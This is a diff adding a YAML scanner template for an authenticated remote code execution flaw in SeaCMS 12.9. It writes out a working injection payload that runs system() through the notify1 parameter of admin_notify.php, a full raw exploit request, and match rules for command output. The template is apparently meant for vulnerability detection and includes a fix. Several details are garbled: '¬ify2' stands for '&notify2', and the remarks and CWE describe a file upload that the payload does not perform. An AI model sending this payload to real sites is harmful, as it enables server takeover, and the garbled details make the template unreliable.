@@ -1,0 +1,99 @@
+Id:
+VulnIde: 'vuln-Tss-0746-2'
+Name: 'X8-2海洋-CMS-RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/SeaCMS_12.9/Upload/pwh4pc/admin_notify.php?action=set'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Cookie: PHPSESSID=8h9dt1md0b4ppcvdrjn64kfsum
+    PostData: |-
+      notify1=1";system("type C:\Windows\win.ini");;//&notify2=2&notify3=3
+    Remark: '第一步：把脚本/文件写进 Web 目录（写请求，语料原文）'
+  - Method: POST
+    Url: '/SeaCMS_12.9/Upload/pwh4pc/admin_notify.php?action=set'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Cookie: PHPSESSID=8h9dt1md0b4ppcvdrjn64kfsum
+    PostData: |-
+      notify1=1";system("type C:\Windows\win.ini");;//¬ify2=2¬ify3=3
+    Remark: '第二步：访问刚写入的文件，检查脚本是否真的生效（判定只看这一步的响应）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+      root:x:0:0
+      www-data
+      nobody:
+      PHP Version
+      php.ini
+      allow_url_fopen
+      nt authority
+      volume serial number
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】X8-2海洋-CMS-RCE
+
+  漏洞描述：
+
+  海洋CMS admin_notify.php 接口处存在远程代码执行漏洞，经过身份验证的远程攻击者可利用该漏洞执行任意代码，写入后门文件，进而控制整个web服务器。
+
+  影响版本：
+
+  SeaCMS 12.9
+
+  网站图片：
+
+  漏洞复现：
+
+  payload：
+
+  POST /SeaCMS_12.9/Upload/pwh4pc/admin_notify.php?action=set HTTP/1.1
+  Host: 127.0.0.1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:126.0) Gecko/20100101 Firefox/126.0
+  Priority: u=1
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Content-Type: application/x-www-form-urlencoded
+  Referer: http://127.0.0.1/SeaCMS_12.9/Upload/pwh4pc/admin_notify.php
+  Sec-Fetch-Dest: document
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Cookie: PHPSESSID=8h9dt1md0b4ppcvdrjn64kfsum
+  Sec-Fetch-Site: same-origin
+  Upgrade-Insecure-Requests: 1
+  Sec-Fetch-Mode: navigate
+  Origin: http://127.0.0.1
+  Accept-Encoding: gzip, deflate, br, zstd
+
+  notify1=1";system("type C:\Windows\win.ini");;//¬ify2=2¬ify3=3
+
+  效果图：
+
+  PS：后台漏洞，有后台权限的可以打， 执行后会有一个保存设置的过程然后页面跳转，需再次请求页面，查看命令执行结果，也可以使用浏览器插件一步到位，如下：
+
+  效果图：
+  【判定依据（两步证据）】第一步把脚本/文件写进 Web 目录（文件名 `admin_notify.php`），**第二步访问同一个文件**并检查响应里是否出现脚本生效/命令输出的特征（`uid=`/`gid=`/`PHP Version` 等）——只有第二步命中才说明写进去的东西真能执行，第一步返回成功并不等于可利用。
+  【副作用】会在目标上留下一个我们写入的文件（语料原文如此）；如需更保守，请把第一步的载荷换成只写一个无害标记文件。
+  【已知边界】第二步路径按语料原文；目标把上传目录设为不可解析时不命中。
+  【语料来源】xsssql（xsssql/aid-17581）
+Solution: |-
+  上传/写入接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；文件重命名后存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给后端）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://127.0.0.1'
+PocType: yaml
+PocNum: 2
+Hash: ""
